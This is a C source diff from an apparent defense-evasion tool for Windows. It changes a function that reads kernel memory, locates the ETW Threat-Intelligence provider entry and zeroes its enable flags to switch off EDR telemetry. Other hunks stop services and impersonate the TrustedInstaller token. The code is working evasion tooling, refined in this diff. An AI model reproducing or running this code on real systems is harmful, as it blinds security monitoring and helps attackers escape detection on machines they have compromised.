@@ -16,8 +16,11 @@ static const unsigned char ft_ti_guid[16] = {
 };
 
 #define FT_ETW_REG_ENTRY_GUID_ENTRY 0x20
-#define FT_ETW_GUID_ENTRY_PROV_GUID  0x10
-#define FT_ETW_GUID_ENTRY_ENABLE     0x60
+#define FT_ETW_GUID_ENTRY_GUID      0x28
+#define FT_ETW_GUID_ENTRY_PROVIDER  0x60
+#define FT_ETW_GUID_ENTRY_ENABLE    0x80
+#define FT_ETW_ENABLE_INFO_SIZE     0x20
+#define FT_ETW_ENABLE_INFO_COUNT    8
 
 static uint32_t rd32b(const uint8_t* p) {
     return (uint32_t)p[0] | ((uint32_t)p[1] << 8) |
@@ -134,6 +137,12 @@ int ft_etwti_disable(ft_ctx* c) {
     uint32_t reg_rva = 0;
     uint64_t reg_handle = 0;
     uint64_t guid_entry = 0;
+    uint8_t blob[0x200];
+    int found = -1;
+    int i;
+    int written = 0;
+    uint32_t value = 0;
+    uint64_t provider = 0;
 
     if (!c) return FT_E_INTERNAL;
 
@@ -151,100 +160,81 @@ int ft_etwti_disable(ft_ctx* c) {
     }
     if (ft_km_read64(c, reg_handle + FT_ETW_REG_ENTRY_GUID_ENTRY, &guid_entry) != FTR_VAL ||
         !ft_is_kernel_ptr(guid_entry)) {
-
-        guid_entry = 0;
+        ft_warn(c, "etwti_no_guid_entry", "\"handle\":\"0x%llx\"",
+                (unsigned long long)reg_handle);
+        return FT_E_ETW;
+    }
+    if (ft_km_read_bytes(c, guid_entry, blob, sizeof blob) == FTR_FAIL) {
+        ft_warn(c, "etwti_read_failed", "\"entry\":\"0x%llx\"",
+                (unsigned long long)guid_entry);
+        return FT_E_ETW;
+    }
+    for (i = 0; i + 16 <= (int)sizeof blob; i++) {
+        if (memcmp(blob + i, ft_ti_guid, 16) == 0) {
+            found = i;
+            break;
+        }
+    }
+    if (found != FT_ETW_GUID_ENTRY_GUID) {
+        ft_warn(c, "etwti_layout_unknown",
+                "\"entry\":\"0x%llx\",\"guid_off\":%d",
+                (unsigned long long)guid_entry, found);
+        return FT_E_ETW;
     }
 
-    {
-    {
-        unsigned char blob[0x200];
-        uint64_t guid_addr = 0;
-        uint64_t entry_addr = 0;
-        int found = -1;
-        int documented = 0;
-        size_t i;
-        uint32_t enable = 0;
-        uint64_t target = 0;
-
-        if (ft_km_read64(c, reg_handle + FT_ETW_REG_ENTRY_GUID_ENTRY, &entry_addr) == FTR_VAL &&
-            ft_is_kernel_ptr(entry_addr) &&
-            ft_km_read_bytes(c, entry_addr, blob, sizeof blob) != FTR_FAIL) {
-            for (i = 0; i + 16 <= sizeof blob; i++) {
-                if (memcmp(blob + i, ft_ti_guid, 16) == 0) {
-                    found = (int)i;
-                    guid_addr = entry_addr + i;
-                    documented = (i == FT_ETW_GUID_ENTRY_PROV_GUID) ? 1 : 0;
-                    break;
-                }
-            }
-        }
-        if (found < 0) {
-
-            if (ft_km_read_bytes(c, reg_handle, blob, sizeof blob) != FTR_FAIL) {
-                for (i = 0; i + 16 <= sizeof blob; i++) {
-                    if (memcmp(blob + i, ft_ti_guid, 16) == 0) {
-                        found = (int)i;
-                        guid_addr = reg_handle + i;
-                        break;
-                    }
-                }
-            }
-        }
-        if (found < 0) {
-            ft_warn(c, "etwti_guid_mismatch", "\"handle\":\"0x%llx\"",
-                    (unsigned long long)reg_handle);
-            return FT_E_ETW;
-        }
-        if (!documented) {
-            ft_warn(c, "etwti_layout_unknown",
-                    "\"guid\":\"0x%llx\",\"hint\":\"report only, not written\"",
-                    (unsigned long long)guid_addr);
-            return FT_E_ETW;
-        }
-        target = entry_addr + FT_ETW_GUID_ENTRY_ENABLE;
-        if (ft_km_read32(c, target, &enable) == FTR_FAIL) {
-            ft_warn(c, "etwti_no_enable", "\"target\":\"0x%llx\"",
-                    (unsigned long long)target);
-            return FT_E_ETW;
-        }
-        if (enable > 1) {
-            ft_warn(c, "etwti_enable_unverified",
-                    "\"target\":\"0x%llx\",\"value\":%u",
-                    (unsigned long long)target, enable);
-            return FT_E_ETW;
-        }
-        if (enable == 0) {
-            ft_ok(c, "etwti_already_disabled", "\"target\":\"0x%llx\"",
-                  (unsigned long long)target);
-            return FT_OK;
-        }
-        if (c->dry_run) {
-            ft_ok(c, "etwti_dryrun", "\"target\":\"0x%llx\",\"enabled\":%u",
-                  (unsigned long long)target, enable);
-            return FT_OK;
-        }
-        {
-            uint64_t zero = 0;
-            if (ft_km_write(c, target, &zero, 8) != 1) {
-                ft_warn(c, "etwti_write_failed", "\"target\":\"0x%llx\"",
-                        (unsigned long long)target);
-                return FT_E_ETW;
-            }
-            {
-                uint32_t back = 0xFFFFFFFFu;
-                if (ft_km_read32(c, target, &back) != FTR_VAL || back != 0) {
-                    ft_err(c, "etwti_verify_failed", "\"target\":\"0x%llx\"",
-                           (unsigned long long)target);
-                    return FT_E_VERIFY;
-                }
-            }
-        }
-        ft_ok(c, "etwti_disabled",
-              "\"target\":\"0x%llx\",\"was_enabled\":%u",
-              (unsigned long long)target, enable);
-        return FT_OK;
+    provider = guid_entry + FT_ETW_GUID_ENTRY_PROVIDER;
+    if (ft_km_read32(c, provider, &value) != FTR_VAL) {
+        ft_warn(c, "etwti_no_enable", "\"target\":\"0x%llx\"",
+                (unsigned long long)provider);
+        return FT_E_ETW;
     }
-}
+    if (value > 1u) {
+        ft_warn(c, "etwti_enable_unverified",
+                "\"target\":\"0x%llx\",\"value\":%u",
+                (unsigned long long)provider, value);
+        return FT_E_ETW;
+    }
+    if (value == 1u) {
+        if (!c->dry_run) {
+            uint32_t zero = 0;
+            if (ft_km_write(c, provider, &zero, 4) != 1 ||
+                ft_km_read32(c, provider, &value) != FTR_VAL || value != 0u) {
+                ft_err(c, "etwti_write_failed", "\"target\":\"0x%llx\"",
+                       (unsigned long long)provider);
+                return FT_E_VERIFY;
+            }
+        }
+        written++;
+    }
+
+    for (i = 0; i < FT_ETW_ENABLE_INFO_COUNT; i++) {
+        uint64_t target = guid_entry + FT_ETW_GUID_ENTRY_ENABLE +
+                          (uint64_t)i * FT_ETW_ENABLE_INFO_SIZE;
+        if (ft_km_read32(c, target, &value) != FTR_VAL) break;
+        if (value != 1u) continue;
+        if (!c->dry_run) {
+            uint32_t zero = 0;
+            if (ft_km_write(c, target, &zero, 4) != 1 ||
+                ft_km_read32(c, target, &value) != FTR_VAL || value != 0u) {
+                ft_warn(c, "etwti_session_write_failed",
+                        "\"target\":\"0x%llx\"", (unsigned long long)target);
+                continue;
+            }
+        }
+        written++;
+    }
+
+    if (written == 0) {
+        ft_ok(c, "etwti_already_disabled", "\"target\":\"0x%llx\"",
+              (unsigned long long)provider);
+    } else if (c->dry_run) {
+        ft_ok(c, "etwti_dryrun", "\"target\":\"0x%llx\",\"entries\":%d",
+              (unsigned long long)provider, written);
+    } else {
+        ft_ok(c, "etwti_disabled", "\"target\":\"0x%llx\",\"entries\":%d",
+              (unsigned long long)provider, written);
+    }
+    return FT_OK;
 }
 
 typedef ULONG (WINAPI *ft_query_all_traces_fn)(PEVENT_TRACE_PROPERTIES,
@@ -723,6 +713,7 @@ int ft_services(ft_ctx* c, const char* const* names, int n, int del) {
         if (!c->dry_run) {
             SERVICE_STATUS ss;
             DWORD wait = 0;
+            memset(&ss, 0, sizeof ss);
             ControlService(svc, SERVICE_CONTROL_STOP, &ss);
             for (wait = 0; wait < 30; wait++) {
                 if (!QueryServiceStatus(svc, &ss)) break;
@@ -935,6 +926,8 @@ int ft_etw_channels(ft_ctx* c) {
 }
 
 static HANDLE g_ti_token = NULL;
+static HANDLE g_ti_prev_token = NULL;
+static int g_ti_had_prev = 0;
 
 static int ft_find_ti_pid(ft_ctx* c, uint32_t* pid) {
     static const char* names[] = {
@@ -976,14 +969,23 @@ int ft_impersonate_ti(ft_ctx* c) {
     }
     CloseHandle(proc);
     if (!DuplicateTokenEx(tok, MAXIMUM_ALLOWED, NULL, SecurityImpersonation,
-                          TokenPrimary, &dup)) {
+                          TokenImpersonation, &dup)) {
         ft_warn(c, "ti_duplicate_failed", "\"err\":%lu", GetLastError());
         CloseHandle(tok);
         return 0;
     }
     CloseHandle(tok);
+    if (OpenThreadToken(GetCurrentThread(), TOKEN_IMPERSONATE | TOKEN_QUERY,
+                        TRUE, &g_ti_prev_token)) {
+        g_ti_had_prev = 1;
+    }
     if (!SetThreadToken(NULL, dup)) {
         ft_warn(c, "ti_impersonate_failed", "\"err\":%lu", GetLastError());
+        if (g_ti_had_prev) {
+            CloseHandle(g_ti_prev_token);
+            g_ti_prev_token = NULL;
+            g_ti_had_prev = 0;
+        }
         CloseHandle(dup);
         return 0;
     }
@@ -994,7 +996,14 @@ int ft_impersonate_ti(ft_ctx* c) {
 
 void ft_revert_ti(void) {
     if (!g_ti_token) return;
-    SetThreadToken(NULL, NULL);
+    if (g_ti_had_prev && g_ti_prev_token) {
+        SetThreadToken(NULL, g_ti_prev_token);
+        CloseHandle(g_ti_prev_token);
+    } else {
+        SetThreadToken(NULL, NULL);
+    }
+    g_ti_prev_token = NULL;
+    g_ti_had_prev = 0;
     CloseHandle(g_ti_token);
     g_ti_token = NULL;
 }
